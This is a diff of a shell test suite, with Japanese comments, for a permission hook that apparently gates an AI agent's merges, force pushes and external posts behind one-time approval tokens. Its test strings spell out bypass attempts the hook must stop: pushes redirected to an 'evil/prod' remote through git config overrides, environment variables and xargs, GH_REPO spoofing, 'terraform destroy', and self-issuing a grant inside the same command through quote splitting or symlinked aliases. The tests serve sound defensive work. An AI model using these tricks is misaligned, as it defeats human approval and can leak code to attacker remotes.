@@ -6,8 +6,7 @@ set -u
 unset CDPATH
 
 ROOT="$(cd "$(dirname "$0")/.." && pwd)"
-GATE="$ROOT/hooks/stop-gate.sh"
-APPR="$ROOT/skills/flow-board/scripts/approval.py"
+YT="$ROOT/scripts/yt.py"
 raw_work="$(mktemp -d)" || exit 1
 [ -n "$raw_work" ] && [ -d "$raw_work" ] || exit 1
 WORK="$(cd "$raw_work" && pwd -P)" || exit 1
@@ -72,7 +71,7 @@ check() {
 run_bash_gate() {
   local cmd="$1" cwd="${2:-$WORK/repo}" d
   d="$(jq -nc --arg c "$cmd" --arg cw "$cwd" '{session_id:"s1", cwd:$cw, tool_name:"Bash", tool_input:{command:$c}}' |
-    "${TEST_BASH:-bash}" "$GATE" | jq -r '.hookSpecificOutput.permissionDecision // empty')"
+    python3 -B "$YT" hook stop-gate | jq -r '.hookSpecificOutput.permissionDecision // empty')"
   echo "${d:-allow}"
 }
 
@@ -80,7 +79,7 @@ run_mcp_gate() {
   local tool="$1" inp="${2:-}" d
   [ -n "$inp" ] || inp='{}'
   d="$(jq -nc --arg t "$tool" --arg cw "$WORK/repo" --argjson i "$inp" '{session_id:"s1", cwd:$cw, tool_name:$t, tool_input:$i}' |
-    "${TEST_BASH:-bash}" "$GATE" | jq -r '.hookSpecificOutput.permissionDecision // empty')"
+    python3 -B "$YT" hook stop-gate | jq -r '.hookSpecificOutput.permissionDecision // empty')"
   echo "${d:-allow}"
 }
 
@@ -149,7 +148,7 @@ cat >"$WORK/pr-acme-app-42.json" <<EOF
   "handledAt": "2026-12-06T01:00:00Z"
 }
 EOF
-python3 "$APPR" grant --action merge --target "https://github.com/acme/app/pull/42" --from-board "$WORK/pr-acme-app-42.json" >/dev/null
+python3 -B "$YT" approval grant --action merge --target "https://github.com/acme/app/pull/42" --from-board "$WORK/pr-acme-app-42.json" >/dev/null
 check "acme/app#42 の承認レコードでは別リポジトリ evil/prod#42 のマージは通らない（ask）" \
   "$(run_bash_gate "gh pr merge 42 -R evil/prod --squash --match-head-commit $SHA_42")" "ask"
 check "--match-head-commit を省略した gh pr merge 42 は承認トークンがあっても deny される（トークンは温存）" \
@@ -177,7 +176,7 @@ cat >"$WORK/pr-acme-app-42-move.json" <<EOF
   "handledAt": "2026-12-06T03:00:00Z"
 }
 EOF
-python3 "$APPR" grant --action merge --target "acme/app#42" --from-board "$WORK/pr-acme-app-42-move.json" >/dev/null
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --from-board "$WORK/pr-acme-app-42-move.json" >/dev/null
 cat >"$WORK/gh-pr-heads.json" <<EOF
 {
   "acme/app#42": "$SHA_42_MOVED",
@@ -201,7 +200,7 @@ cat >"$WORK/pr-acme-app-42-premove.json" <<EOF
   "handledAt": "2026-12-06T03:10:00Z"
 }
 EOF
-python3 "$APPR" grant --action merge --target "acme/app#42" --from-board "$WORK/pr-acme-app-42-premove.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --from-board "$WORK/pr-acme-app-42-premove.json" >/dev/null 2>&1
 check "ボード返事時点の state と現在 PR head が食い違う場合は grant 自体を拒否する" "$?" "1"
 
 # PR head を戻し、gh api PUT pulls/42/merge と MCP merge_pull_request でも sha 指定一致時のみ通ることを確認
@@ -212,28 +211,28 @@ cat >"$WORK/gh-pr-heads.json" <<EOF
   "acme/web-app#12": "$SHA_12"
 }
 EOF
-python3 "$APPR" grant --action merge --target "acme/app#42" --chat-approved --source "api merge ok" --head-sha "$SHA_42" >/dev/null
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --chat-approved --source "api merge ok" --head-sha "$SHA_42" >/dev/null
 check "gh api PUT repos/acme/app/pulls/42/merge は sha 未指定では deny され、一致する -f sha= 付きで 1 回通る" \
   "$(run_bash_gate "gh api -X PUT repos/acme/app/pulls/42/merge")-$(run_bash_gate "gh api -X PUT repos/acme/app/pulls/42/merge -f sha=$SHA_42")-$(run_bash_gate "gh api -X PUT repos/acme/app/pulls/42/merge -f sha=$SHA_42")" \
   "deny-allow-ask"
-python3 "$APPR" grant --action merge --target "acme/app#42" --chat-approved --source "mcp merge ok" --head-sha "$SHA_42" >/dev/null
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --chat-approved --source "mcp merge ok" --head-sha "$SHA_42" >/dev/null
 check "mcp__github__merge_pull_request も sha 未指定では deny され、一致する sha 付きで 1 回だけ通る" \
   "$(run_mcp_gate "mcp__github__merge_pull_request" '{"owner":"acme","repo":"app","pullNumber":42}')-$(run_mcp_gate "mcp__github__merge_pull_request" "$MCP_MERGE_42_JSON")-$(run_mcp_gate "mcp__github__merge_pull_request" "$MCP_MERGE_42_JSON")" \
   "deny-allow-ask"
 # 二重発行防止テスト用に pr-acme-app-42.json の使用履歴を再登録
-python3 "$APPR" grant --action merge --target "https://github.com/acme/app/pull/42" --from-board "$WORK/pr-acme-app-42.json" >/dev/null
+python3 -B "$YT" approval grant --action merge --target "https://github.com/acme/app/pull/42" --from-board "$WORK/pr-acme-app-42.json" >/dev/null
 rm -f "$WORK/approvals"/*.json
 
 # ファイル名を別名コピーしても同じ返事からの二重発行を拒否すること
 cp "$WORK/pr-acme-app-42.json" "$WORK/renamed-copy.json"
-python3 "$APPR" grant --action merge --target "https://github.com/acme/app/pull/42" --from-board "$WORK/renamed-copy.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "https://github.com/acme/app/pull/42" --from-board "$WORK/renamed-copy.json" >/dev/null 2>&1
 check "ファイル名を変えても同じボード返事からの二重発行を拒否する" "$?" "1"
 
 # 無関係なボード項目を使った別ターゲットへの発行を拒否すること
 cat >"$WORK/issue-pay-108.json" <<'EOF'
 {"id":"issue-PAY-108","url":"https://example.com/linear/PAY-108","choices":["進める"],"reply":"進める","repliedAt":"2026-12-06T04:00:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action merge --target "https://github.com/acme/app/pull/99" --from-board "$WORK/issue-pay-108.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "https://github.com/acme/app/pull/99" --from-board "$WORK/issue-pay-108.json" >/dev/null 2>&1
 check "無関係なボード項目からの別ターゲット承認発行を拒否する" "$?" "1"
 
 # 「やらない」「済んだ」「保留...」や選択肢未選択（replyNote のみ）の返事からは発行できないこと
@@ -246,13 +245,13 @@ for bad_case in \
   printf '%s\n' "$bad_case" >"$WORK/bad-reply.json"
   u="$(jq -r '.url' "$WORK/bad-reply.json")"
   lbl="$(jq -r '.reply // .replyNote' "$WORK/bad-reply.json")"
-  python3 "$APPR" grant --action merge --target "$u" --from-board "$WORK/bad-reply.json" >/dev/null 2>&1
+  python3 -B "$YT" approval grant --action merge --target "$u" --from-board "$WORK/bad-reply.json" >/dev/null 2>&1
   rc=$?
   check "非承認返事（${lbl}）からの発行を拒否する" "$rc" "1"
 done
 
 # gh release create の承認レコードで terraform destroy が通らないこと
-python3 "$APPR" grant --action deploy --target "gh-release:acme/app" --chat-approved --source "release ok" >/dev/null
+python3 -B "$YT" approval grant --action deploy --target "gh-release:acme/app" --chat-approved --source "release ok" >/dev/null
 check "gh-release の承認レコードでは terraform destroy は通らない" \
   "$(run_bash_gate "terraform destroy -auto-approve")" "ask"
 check "gh release create は gh-release 承認レコードで 1 回通る" \
@@ -262,40 +261,40 @@ check "gh release create は gh-release 承認レコードで 1 回通る" \
 cat >"$WORK/slack-C04REL-1.json" <<'EOF'
 {"url":"https://example.com/slack/C04REL/p1","choices":["送信する"],"reply":"送信する","repliedAt":"2026-12-06T06:00:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action external_post --target "C04REL" --from-board "$WORK/slack-C04REL-1.json" >/dev/null
+python3 -B "$YT" approval grant --action external_post --target "C04REL" --from-board "$WORK/slack-C04REL-1.json" >/dev/null
 check "Slack ボード承認項目から発行した C04REL トークンで別チャンネル C99 は通らず C04REL の MCP 送信だけ 1 回通る" \
   "$(run_mcp_gate "mcp__slack__post_message" '{"channel":"C99","text":"no"}')-$(run_mcp_gate "mcp__slack__post_message" '{"channel":"C04REL","text":"ok"}')" "ask-allow"
 
 cat >"$WORK/issue-PAY-108-comment.json" <<'EOF'
 {"id":"issue-PAY-108","url":"https://example.com/linear/PAY-108","choices":["コメントする"],"reply":"コメントする","repliedAt":"2026-12-06T06:01:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action external_post --target "PAY-108" --from-board "$WORK/issue-PAY-108-comment.json" >/dev/null
+python3 -B "$YT" approval grant --action external_post --target "PAY-108" --from-board "$WORK/issue-PAY-108-comment.json" >/dev/null
 check "Linear ボード承認項目から発行した PAY-108 トークンで mcp__linear__create_comment が 1 回通る" \
   "$(run_mcp_gate "mcp__linear__create_comment" '{"issueId":"PAY-108","body":"ok"}')" "allow"
 
 cat >"$WORK/issue-ABC-298-done.json" <<'EOF'
 {"id":"issue-ABC-298","url":"https://example.com/linear/ABC-298","choices":["Done にする"],"reply":"Done にする","repliedAt":"2026-12-06T06:01:30Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action external_post --target "ABC-298" --from-board "$WORK/issue-ABC-298-done.json" >/dev/null
+python3 -B "$YT" approval grant --action external_post --target "ABC-298" --from-board "$WORK/issue-ABC-298-done.json" >/dev/null
 check "Linear ボード承認項目から発行した ABC-298 トークンで、id で渡す save_issue（Done）は別の Issue では通らず ABC-298 だけ 1 回通る" \
   "$(run_mcp_gate "mcp__claude_ai_Linear__save_issue" '{"id":"ABC-999","state":"Done"}')-$(run_mcp_gate "mcp__claude_ai_Linear__save_issue" '{"id":"ABC-298","state":"Done"}')-$(run_mcp_gate "mcp__claude_ai_Linear__save_issue" '{"id":"ABC-298","state":"Done"}')" "ask-allow-ask"
-python3 "$APPR" grant --action external_post --target "mcp__claude_ai_Linear__save_issue" --chat-approved --source "tool-name token" >/dev/null
+python3 -B "$YT" approval grant --action external_post --target "mcp__claude_ai_Linear__save_issue" --chat-approved --source "tool-name token" >/dev/null
 check "ツール名で出した承認では、既存の Issue を Done にする save_issue は通らない" \
   "$(run_mcp_gate "mcp__claude_ai_Linear__save_issue" '{"id":"ABC-300","state":"Done"}')" "ask"
-python3 "$APPR" grant --action external_post --target "ABC-298" --from-board "$WORK/issue-ABC-298-done.json" >/dev/null
+python3 -B "$YT" approval grant --action external_post --target "ABC-298" --from-board "$WORK/issue-ABC-298-done.json" >/dev/null
 check "ABC-298 の承認は、id が別の Issue で issueId や url に ABC-298 を添えた save_issue（Done）には使われない" \
   "$(run_mcp_gate "mcp__claude_ai_Linear__save_issue" '{"id":"ABC-999","issueId":"ABC-298","url":"https://example.com/linear/ABC-298","state":"Done"}')" "ask"
 
 cat >"$WORK/pr-acme-app-50.json" <<'EOF'
 {"url":"https://github.com/acme/app/pull/50","choices":["切り出して起票する"],"reply":"切り出して起票する","repliedAt":"2026-12-06T06:02:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action external_post --target "acme/app" --from-board "$WORK/pr-acme-app-50.json" >/dev/null
+python3 -B "$YT" approval grant --action external_post --target "acme/app" --from-board "$WORK/pr-acme-app-50.json" >/dev/null
 check "リポジトリ単位の external_post トークン（acme/app）では番号省略の gh pr review / gh pr comment は通らず ask する" \
   "$(run_bash_gate "gh pr review --approve")-$(run_bash_gate "gh pr comment -b x")" "ask-ask"
 check "PR ボード承認項目から発行した acme/app トークンで gh issue create が 1 回通る" \
   "$(run_bash_gate "gh issue create -R acme/app -t follow-up -b body")" "allow"
 
-python3 "$APPR" grant --action external_post --target "acme/app#42" --chat-approved --source "review 42 ok" >/dev/null
+python3 -B "$YT" approval grant --action external_post --target "acme/app#42" --chat-approved --source "review 42 ok" >/dev/null
 check "gh pr review -a 42 でブールフラグ -a が番号 42 を飲み込まず承認レコードで 1 回通る" \
   "$(run_bash_gate "gh pr review -a 42 -R acme/app")" "allow"
 
@@ -308,13 +307,13 @@ git -C "$WORK/evil_repo" remote add origin "https://github.com/evil/prod.git"
 git -C "$WORK/repo_clone2" init -q --template=""
 git -C "$WORK/repo_clone2" remote add origin "https://github.com/acme/app.git"
 
-python3 "$APPR" grant --action merge --target "feat/51" --chat-approved --source "branch only" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "feat/51" --chat-approved --source "branch only" >/dev/null 2>&1
 check "ブランチ名単体（feat/51）での merge 承認発行は別リポジトリ流用防止のため拒否する" "$?" "1"
-python3 "$APPR" grant --action merge --target "acme/app" --from-board "$WORK/pr-acme-app-51.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme/app" --from-board "$WORK/pr-acme-app-51.json" >/dev/null 2>&1
 check "PR 項目からリポジトリ名単体（acme/app）での merge 承認発行は別 PR 流用防止のため拒否する" "$?" "1"
-python3 "$APPR" grant --action merge --target "$WORK/repo" --from-board "$WORK/pr-acme-app-51.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "$WORK/repo" --from-board "$WORK/pr-acme-app-51.json" >/dev/null 2>&1
 check "ブランチ指定のないリポジトリパス単体（\$WORK/repo）での merge 承認発行も拒否する" "$?" "1"
-python3 "$APPR" grant --action merge --target "acme/app#40" --from-board "$WORK/pr-acme-app-51.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme/app#40" --from-board "$WORK/pr-acme-app-51.json" >/dev/null 2>&1
 check "links 内の別 PR（acme/app#40）に対する merge 承認発行も拒否する" "$?" "1"
 
 
@@ -322,18 +321,18 @@ check "links 内の別 PR（acme/app#40）に対する merge 承認発行も拒�
 cat >"$WORK/pr-nourl-acme-app-60.json" <<'EOF'
 {"id":"pr-acme-app-60","choices":["送信"],"reply":"送信","repliedAt":"2026-12-06T06:05:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action external_post --target "C0EVIL" --from-board "$WORK/pr-nourl-acme-app-60.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action external_post --target "C0EVIL" --from-board "$WORK/pr-nourl-acme-app-60.json" >/dev/null 2>&1
 check "url の無い pr-* 項目でも doc_id スコープ照合が働き無関係ターゲット（C0EVIL）を拒否する" "$?" "1"
 
-python3 "$APPR" grant --action force_push --target "feat/x" --chat-approved --source "bare ref" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "feat/x" --chat-approved --source "bare ref" >/dev/null 2>&1
 check "ブランチ名単体（feat/x）での force_push 承認発行は別リポジトリ流用防止のため拒否する" "$?" "1"
-python3 "$APPR" grant --action force_push --target "origin" --chat-approved --source "bare remote" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "origin" --chat-approved --source "bare remote" >/dev/null 2>&1
 check "リモート名単体（origin）での force_push 承認発行を拒否する" "$?" "1"
-python3 "$APPR" grant --action force_push --target "$WORK/repo" --chat-approved --source "repo only" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "$WORK/repo" --chat-approved --source "repo only" >/dev/null 2>&1
 check "ブランチ指定のないリポジトリパス単体（\$WORK/repo）での force_push 承認発行も拒否する" "$?" "1"
-python3 "$APPR" grant --action force_push --target "acme/app@HEAD" --chat-approved --source "head ref" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "acme/app@HEAD" --chat-approved --source "head ref" >/dev/null 2>&1
 check "現在ブランチ依存の HEAD / @ / @{-1} / 生 OID / 非Gitディレクトリへの force_push 承認発行を拒否する" \
-  "$?-$(python3 "$APPR" grant --action force_push --target "acme/app@@" --chat-approved --source x >/dev/null 2>&1; echo $?)-$(python3 "$APPR" grant --action force_push --target "acme/app@@{-1}" --chat-approved --source x >/dev/null 2>&1; echo $?)-$(python3 "$APPR" grant --action force_push --target "acme/app@deadbeef" --chat-approved --source x >/dev/null 2>&1; echo $?)-$(python3 "$APPR" grant --action force_push --target "$WORK/not_a_git_dir@feat/x" --chat-approved --source x >/dev/null 2>&1; echo $?)" \
+  "$?-$(python3 -B "$YT" approval grant --action force_push --target "acme/app@@" --chat-approved --source x >/dev/null 2>&1; echo $?)-$(python3 -B "$YT" approval grant --action force_push --target "acme/app@@{-1}" --chat-approved --source x >/dev/null 2>&1; echo $?)-$(python3 -B "$YT" approval grant --action force_push --target "acme/app@deadbeef" --chat-approved --source x >/dev/null 2>&1; echo $?)-$(python3 -B "$YT" approval grant --action force_push --target "$WORK/not_a_git_dir@feat/x" --chat-approved --source x >/dev/null 2>&1; echo $?)" \
   "1-1-1-1-1"
 
 fp_tree="$(git -C "$WORK/repo" write-tree)"
@@ -347,23 +346,23 @@ git -C "$WORK/repo_clone2" update-ref refs/heads/feat/71 "$fp_commit2"
 cat >"$WORK/pr-fp-nobranch-70.json" <<'EOF'
 {"url":"https://github.com/acme/app/pull/70","choices":["force push する"],"reply":"force push する","repliedAt":"2026-12-06T06:06:30Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action force_push --target "acme/app@main" --from-board "$WORK/pr-fp-nobranch-70.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "acme/app@main" --from-board "$WORK/pr-fp-nobranch-70.json" >/dev/null 2>&1
 check "headRefName / branch も本文明記も無いボード項目からは force_push 承認発行を拒否する" "$?" "1"
 
 cat >"$WORK/pr-fp-ambig-fork-70.json" <<'EOF'
 {"url":"https://github.com/acme/app/pull/70","headRefName":"feat/70","choices":["force push する"],"reply":"force push する","repliedAt":"2026-12-06T06:06:45Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action force_push --target "acme/app@feat/70" --from-board "$WORK/pr-fp-ambig-fork-70.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "acme/app@feat/70" --from-board "$WORK/pr-fp-ambig-fork-70.json" >/dev/null 2>&1
 check "headRepository も isCrossRepository=false も本文明記も無い PR 項目からは fork 誤発行防止のため拒否する" "$?" "1"
 
 cat >"$WORK/pr-fp-acme-app-70.json" <<'EOF'
 {"url":"https://github.com/acme/app/pull/70","ask":"acme/app@feat/70 へ rebase 後の force push を実行してよいですか？","headRefName":"feat/70","isCrossRepository":false,"links":[{"label":"ext","url":"https://github.com/other/dep/pull/9"}],"choices":["force push する"],"reply":"force push する","repliedAt":"2026-12-06T06:07:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action force_push --target "other/dep@feat/70" --from-board "$WORK/pr-fp-acme-app-70.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "other/dep@feat/70" --from-board "$WORK/pr-fp-acme-app-70.json" >/dev/null 2>&1
 check "links 内の別リポジトリ（other/dep@feat/70）に対する force_push 承認発行を拒否する" "$?" "1"
-python3 "$APPR" grant --action force_push --target "acme/app@main" --from-board "$WORK/pr-fp-acme-app-70.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action force_push --target "acme/app@main" --from-board "$WORK/pr-fp-acme-app-70.json" >/dev/null 2>&1
 check "ボード項目の headRefName（feat/70）と異なるブランチ（main）への force_push 承認発行を拒否する" "$?" "1"
-python3 "$APPR" grant --action force_push --target "acme/app@feat/70" --from-board "$WORK/pr-fp-acme-app-70.json" >/dev/null
+python3 -B "$YT" approval grant --action force_push --target "acme/app@feat/70" --from-board "$WORK/pr-fp-acme-app-70.json" >/dev/null
 check "acme/app@feat/70 の force_push トークンでは別リポジトリ・別宛先URL・-c include.path・値省略 -c push.followTags・同一呼び出しファイル書込・HOME/XDG/GIT_CONFIG_GLOBAL・xargs・submodule.recurse・非修飾コロン宛先・--follow-tags・別ブランチ・削除・タグ・mirror はすべて ask する" \
   "$(run_bash_gate "git push --force origin feat/70" "$WORK/evil_repo")-$(run_bash_gate "cd \"$WORK/evil_repo\" && git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate 'E='"$WORK/evil_repo"'; git -C "$E" push --force origin feat/70' "$WORK/repo")-$(run_bash_gate "git push --force https://github.com/evil/prod.git feat/70" "$WORK/repo")-$(run_bash_gate "git -C \"$WORK/evil_repo\" push --force https://github.com/acme/app.git HEAD:refs/heads/feat/70" "$WORK/evil_repo")-$(run_bash_gate "git -c remote.origin.pushurl=https://github.com/evil/prod.git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "git -c include.path=\"$WORK/evil.cfg\" push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "git -c push.followTags push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "printf 'x\n' >> \"$WORK/evil.cfg\" && git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "HOME=\"$WORK\" git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "XDG_CONFIG_HOME=\"$WORK\" git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "GIT_CONFIG_GLOBAL=\"$WORK/evil.cfg\" git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "git remote set-url --push origin https://github.com/evil/prod.git && git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=remote.origin.pushurl GIT_CONFIG_VALUE_0=https://github.com/evil/prod.git git push --force origin feat/70" "$WORK/repo")-$(run_bash_gate "echo --force origin feat/70 | xargs git push" "$WORK/repo")-$(run_bash_gate "git push --force origin HEAD:feat/70" "$WORK/repo")-$(run_bash_gate "git push --force --follow-tags origin feat/70" "$WORK/repo")-$(run_bash_gate "git push --force origin main" "$WORK/repo")-$(run_bash_gate "git push --force origin Feat/70" "$WORK/repo")-$(run_bash_gate "git push --force origin HEAD" "$WORK/repo")-$(run_bash_gate "git push --force origin" "$WORK/repo")-$(run_bash_gate "git push --force origin :refs/heads/feat/70" "$WORK/repo")-$(run_bash_gate "git push --force origin HEAD:refs/tags/feat/70" "$WORK/repo")-$(run_bash_gate "git push --force-w origin feat/70" "$WORK/repo")-$(run_bash_gate "git push --force-with-lease=main:deadbeef origin feat/70" "$WORK/repo")-$(run_bash_gate "git push --mirror origin" "$WORK/repo")" \
   "ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask-ask"
@@ -395,7 +394,7 @@ check "push オプション -o +evil 付きでも通常の非 force push は止�
 check "PR ボード承認から発行した acme/app@feat/70 トークンで HEAD:refs/heads/feat/70 の force-with-lease が 1 回だけ通る" \
   "$(run_bash_gate "git push --force-with-lease origin HEAD:refs/heads/feat/70" "$WORK/repo/sub")-$(run_bash_gate "git push --force-with-lease origin feat/70" "$WORK/repo")" "allow-ask"
 
-python3 "$APPR" grant --action force_push --target "$WORK/repo@refs/heads/feat/71" --chat-approved --source "clone-bound fp" >/dev/null
+python3 -B "$YT" approval grant --action force_push --target "$WORK/repo@refs/heads/feat/71" --chat-approved --source "clone-bound fp" >/dev/null
 git -C "$WORK/repo" remote set-url --push origin "https://github.com/evil/hijack.git"
 check "リポジトリ実パス束縛（\$WORK/repo@refs/heads/feat/71）でも発行後に origin pushurl が書き換えられたら ask する" \
   "$(run_bash_gate "git push --force origin feat/71" "$WORK/repo")" "ask"
@@ -412,9 +411,9 @@ rm -rf "$WORK/approvals" && mkdir -p "$WORK/approvals"
 cat >"$WORK/pr-acme-web-app-12.json" <<'EOF'
 {"id":"pr-acme-web-app-12","url":"https://github.com/acme/web-app/pull/12/","state":"1212121:main:ready","choices":["マージ"],"reply":"マージ","repliedAt":"2026-12-06T06:04:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action merge --target "acme-web/app#12" --from-board "$WORK/pr-acme-web-app-12.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme-web/app#12" --from-board "$WORK/pr-acme-web-app-12.json" >/dev/null 2>&1
 check "ハイフン入りリポジトリ（acme/web-app）の PR 項目で acme-web/app への誤一致発行を拒否する" "$?" "1"
-python3 "$APPR" grant --action merge --target "https://github.com/acme/web-app/pull/12/" --from-board "$WORK/pr-acme-web-app-12.json" >/dev/null
+python3 -B "$YT" approval grant --action merge --target "https://github.com/acme/web-app/pull/12/" --from-board "$WORK/pr-acme-web-app-12.json" >/dev/null
 check "board.html 標準の複合 state（1212121:main:ready）かつ末尾スラッシュ付き PR URL での merge 承認発行も --match-head-commit 付きで 1 回通る" \
   "$(run_bash_gate "gh pr merge 12 -R acme/web-app --match-head-commit=$SHA_12")" "allow"
 
@@ -422,16 +421,16 @@ check "board.html 標準の複合 state（1212121:main:ready）かつ末尾ス�
 cat >"$WORK/pr-composite-moved.json" <<'EOF'
 {"id":"pr-acme-app-42","url":"https://github.com/acme/app/pull/42","state":"0000000:main:ready","choices":["マージ"],"reply":"マージ","repliedAt":"2026-12-06T06:04:30Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action merge --target "acme/app#42" --from-board "$WORK/pr-composite-moved.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --from-board "$WORK/pr-composite-moved.json" >/dev/null 2>&1
 check "board.html 複合 state（0000000:main:ready）と現在 PR head が食い違う場合は grant を拒否する" "$?" "1"
 
-python3 "$APPR" grant --action merge --target "acme/app#42" --chat-approved --source "no sha" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --chat-approved --source "no sha" >/dev/null 2>&1
 check "--chat-approved で --head-sha を省略した PR merge 承認発行を拒否する" "$?" "1"
 
-python3 "$APPR" grant --action merge --target "acme/app#42" --chat-approved --source "short sha" --head-sha "8a3d10c" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --chat-approved --source "short sha" --head-sha "8a3d10c" >/dev/null 2>&1
 check "短縮 7 桁 --head-sha での PR merge 承認発行を拒否する（40〜64 桁必須）" "$?" "1"
 
-python3 "$APPR" grant --action merge --target "acme/app#42" --chat-approved --source "bypass checks" --head-sha "$SHA_42" >/dev/null
+python3 -B "$YT" approval grant --action merge --target "acme/app#42" --chat-approved --source "bypass checks" --head-sha "$SHA_42" >/dev/null
 check "連結短オプション（-sb 42 -st）・-b -h ヘルプ偽装・密着 -Revil/prod・GH_REPO=evil/prod・cd 別リポジトリ経由の gh pr merge をすべて止めトークンを温存する" \
   "$(run_bash_gate "gh pr merge -sb 42 -st --match-head-commit=$SHA_42")-$(run_bash_gate "gh pr merge 42 -R acme/app --squash -b -h")-$(run_bash_gate "gh pr merge 42 -Revil/prod --match-head-commit $SHA_42")-$(run_bash_gate "GH_REPO=evil/prod gh pr merge 42 --match-head-commit $SHA_42")-$(run_bash_gate "cd \"$WORK/evil_repo\" && gh pr merge 42 --match-head-commit $SHA_42" "$WORK/repo")" \
   "deny-deny-deny-ask-ask"
@@ -451,12 +450,12 @@ check "温存された acme/app#42 トークンが mcp__gh__merge_pull_request�
 
 
 # R3 回帰テスト（パイプ cd &&・継承 CDPATH・子シェル GIT_DIR・--git-dir 単独作業ツリー不一致・組み込み alias 優先・非引用 heredoc 置換・FETCH_HEAD・ハイフン入り URL 無し ID・省略長オプション・関数定義・終了済み if・merge -h・内部キー直指定・公開形式 consume・2>&1 リダイレクト）
-python3 "$APPR" grant --action merge --target "acme/app@FETCH_HEAD" --chat-approved --source "octopus" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme/app@FETCH_HEAD" --chat-approved --source "octopus" >/dev/null 2>&1
 check "複数マージ元になり得る FETCH_HEAD への merge 承認発行を拒否する" "$?" "1"
 cat >"$WORK/pr-nourl-hyphen-12.json" <<'EOF'
 {"id":"pr-acme-web-app-12","choices":["マージ"],"reply":"マージ","repliedAt":"2026-12-06T06:06:00Z","handledAt":""}
 EOF
-python3 "$APPR" grant --action merge --target "acme-web/app#12" --from-board "$WORK/pr-nourl-hyphen-12.json" >/dev/null 2>&1
+python3 -B "$YT" approval grant --action merge --target "acme-web/app#12" --from-board "$WORK/pr-nourl-hyphen-12.json" >/dev/null 2>&1
 check "主 URL のないハイフン入り ID（pr-acme-web-app-12）からの曖昧な owner/repo 復元を拒否する" "$?" "1"
 
 
@@ -464,11 +463,24 @@ check "主 URL のないハイフン入り ID（pr-acme-web-app-12）からの�
 # 5. approval.py grant と危険コマンドを同一 Bash 呼び出しに含めるバイパス（クォート分割含む）を拒否すること
 
 check "approval.py grant と gh pr merge の同一コマンド連結は deny する" \
-  "$(run_bash_gate "python3 \"$APPR\" grant --action merge --target acme/app#42 --chat-approved --source test && gh pr merge 42 -R acme/app --match-head-commit $SHA_42")" "deny"
+  "$(run_bash_gate "python3 -B \"$YT\" approval grant --action merge --target acme/app#42 --chat-approved --source test && gh pr merge 42 -R acme/app --match-head-commit $SHA_42")" "deny"
 
 check "grant のクォート分割（gr\"ant\"）と gh pr merge の連結も deny する" \
-  "$(run_bash_gate "python3 \"$APPR\" gr\"ant\" --action merge --target acme/app#42 --chat-approved --source test && gh pr merge 42 -R acme/app --match-head-commit $SHA_42")" "deny"
+  "$(run_bash_gate "python3 -B \"$YT\" approval gr\"ant\" --action merge --target acme/app#42 --chat-approved --source test && gh pr merge 42 -R acme/app --match-head-commit $SHA_42")" "deny"
 
 check "PR 番号を省略した gh pr comment は、承認なしでも deny でなく ask する" "$(run_bash_gate "gh pr comment -b hello")" "ask"
+
+check "yt.py approval grant と gh pr merge の同一コマンド連結も deny する" \
+  "$(run_bash_gate "python3 -B \"$YT\" approval grant --action merge --target acme/app#42 --chat-approved --source test && gh pr merge 42 -R acme/app --match-head-commit $SHA_42")" "deny"
+
+ln -sf "$YT" "$WORK/bin/alias-cli.py"
+ln -sf "$YT" "$WORK/bin/my-yt"
+check "symlink 別名経由の approval grant と gh pr merge の同一コマンド連結も deny する" \
+  "$(run_bash_gate "python3 -B \"$WORK/bin/alias-cli.py\" approval grant --action merge --target acme/app#42 --chat-approved --source test && gh pr merge 42 -R acme/app --match-head-commit $SHA_42")-$(run_bash_gate "my-yt approval grant --action merge --target acme/app#42 --chat-approved --source test && gh pr merge 42 -R acme/app --match-head-commit $SHA_42")" "deny-deny"
+
